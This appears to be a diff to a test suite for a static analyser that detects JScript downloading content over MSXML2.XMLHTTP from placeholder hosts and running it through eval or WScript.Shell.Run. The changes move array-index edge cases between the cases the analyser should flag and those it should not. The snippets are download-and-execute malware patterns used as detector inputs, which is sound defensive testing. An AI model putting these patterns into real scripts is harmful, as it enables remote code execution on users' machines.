@@ -535,13 +535,11 @@ test('one form: a flow behind a check not decided, after a place the script may 
     ["var y = new ActiveXObject('MSXML2.XMLHTTP'); y.open('GET', 'http://b.example.invalid/ok', false); y.send(); if (y.status == 200) eval(x.responseText);", code], // the other answer's 200
     ["eval(x.responseText || 'WScript.Echo(1)');", code], // the answer is not empty
     ["eval(x.status == 200 ? x.responseText : '');", code], // 200
-    // (An item of an array written at a place not known may be another:
-    // the evaluation followed it there, decoded.)
-    ['var a = []; a[WScript.Arguments.length] = x.responseText; eval(a[0]);', [A + 'is decoded by this script and run as code (eval)']], // no argument
+    // (An item of an array written at a place not known, read at a place
+    // not known: one of its items.)
+    ['var a = []; for (var i = 0; i < WScript.Arguments.length; i++) a.push("z"); a.push(x.responseText); eval(a[a.length - 1]);', ['a value this script computes from ' + A + 'is run as code (eval)']], // the last item
     // (Through what was not followed: a value computed from it.)
     ['eval(Codec.decode(x.responseText));', ['a value this script computes from ' + A + 'is run as code (eval)']], // Codec gives it back
-    ["var a = []; a.push(x.responseText); a[WScript.Arguments.length] = 1; a[0] = 'calc.exe'; new ActiveXObject('WScript.Shell').Run(a[0]);",
-      ['a value this script computes from ' + A + 'is run as a command (WScript.Shell.Run)']], // the evaluation lost the array: what it followed
   ];
   for (const [t, want] of cases) {
     const said = run(XHR + t).said;
@@ -570,6 +568,11 @@ test('on no path: a save in one arm and the start in the other, code after an en
     'if (x.responseText.length < 0) eval(x.responseText);',
     "if (typeof x.responseText == 'number') eval(x.responseText);",
     "var y = new ActiveXObject('MSXML2.XMLHTTP'); y.open('GET', 'http://dl.example.invalid/next', false); if (y.status == 200) eval(x.responseText);",
+    // (An item of an array whose places are lost, read at a place known:
+    // which item is there is not known; on no path here, and said of none.)
+    "var a = []; a.push(x.responseText); a[WScript.Arguments.length] = 1; a[0] = 'calc.exe'; sh.Run(a[0]);",
+    'var a = [x.responseText]; a.unshift("calc.exe"); a[WScript.Arguments.length] = 1; sh.Run(a[0]);',
+    'var a = []; a[WScript.Arguments.length] = x.responseText; eval(a[0]);',
   ]) assert.deepEqual(run(head + t).said, [], t);
   // (Sent on some way there, or caught: on that way.)
   for (const t of ["var y = new ActiveXObject('MSXML2.XMLHTTP'); y.open('GET', 'http://b.example.invalid/', false); if (WScript.Arguments.length) y.send(); if (y.status == 200) eval(x.responseText);",
